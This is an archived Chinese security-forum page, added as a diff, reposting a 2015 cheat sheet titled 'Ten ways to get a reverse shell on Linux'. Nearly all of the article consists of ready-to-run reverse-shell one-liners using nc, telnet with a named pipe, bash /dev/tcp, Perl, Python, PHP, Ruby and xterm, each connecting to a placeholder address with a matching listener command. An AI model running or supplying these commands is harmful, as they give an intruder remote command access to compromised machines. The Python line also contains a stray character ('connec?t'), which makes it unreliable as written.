@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Linux下反弹的10种方法</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Linux下反弹的10种方法</h1>
+
+<div class="meta">
+
+作者：samgreen
+
+<br>
+
+发布时间：2015-04-08 19:57:27
+
+<br>
+
+浏览：14263
+
+&nbsp;&nbsp;
+
+评论：22
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Linux下反弹的10种方法</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-04-08 19:57:27</span>
+<span class="meta_comments"><a href="articles-29650.html#comments">22</a></span>
+                        <span class="meta_author"><a href="members-profile-7024.html" title="samgreen" rel="author" class="article-meta-data"><i class="fa fa-user"></i>samgreen</a></span>
+                        <span class="meta_eyes">14263</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+转载的自Kaotic Creations，<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fkaoticcreations.blogspot.kr%2F2012%2F01%2Fbind-back-connect-reference-guide.html" target="_blank">http://kaoticcreations.blogspot.kr/2012/01/bind-back-connect-reference-guide.html</a><br>
+<br>
+方法1. <br>
+SHELL执行： nc 192.168.1.133 8080 -e /bin/bash<br>
+监听执行 　：nc -n -vv -l -p 8080<br>
+<br>
+方法2：<br>
+SHELL执行：mknod backpipe p &amp;&amp; nc 192.168.1.133 8080 0&lt;backpipe | /bin/bash 1&gt;backpipe<br>
+监听执行： nc -n -vv -l -p 8080<br>
+<br>
+方法3：<br>
+SHELL执行：mknod backpipe p &amp;&amp; telnet 192.168.1.133 8080 0&lt;backpipe | /bin/bash 1&gt;backpipe<br>
+监听执行：nc -n -vv -l -p 8080<br>
+<br>
+方法4：<br>
+SHELL执行：<br>
+telnet 127.0.0.1 8080 | /bin/bash | telnet 127.0.0.1 8888<br>
+监听执行：<br>
+ nc -n -vv -l -p 8888<br>
+<br>
+方法5：<br>
+bash -i &gt;&amp; /dev/tcp/10.0.0.1/8080 0&gt;&amp;1<br>
+<br>
+方法6：<br>
+perl -e 'use Socket;$i="10.0.0.1";$p=1234;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,"&gt;&amp;S");open(STDOUT,"&gt;&amp;S");open(STDERR,"&gt;&amp;S");exec("/bin/sh -i");};'<br>
+<br>
+<br>
+方法7：<br>
+python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connec?t(("10.0.0.1",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'<br>
+<br>
+方法8：<br>
+php -r '$sock=fsockopen("10.0.0.1",1234);exec("/bin/sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");'<br>
+<br>
+方法9：<br>
+ruby -rsocket -e'f=TCPSocket.open("10.0.0.1",1234).to_i;exec sprintf("/bin/sh -i &lt;&amp;%d &gt;&amp;%d 2&gt;&amp;%d",f,f,f)'<br>
+<br>
+方法10：<br>
+xterm -display 10.0.0.1:1</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Wireless-articles.html">手机无线</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7024.html"><span>samgreen</span></a><span class="posts">4篇文章</span><span class="posts">248篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
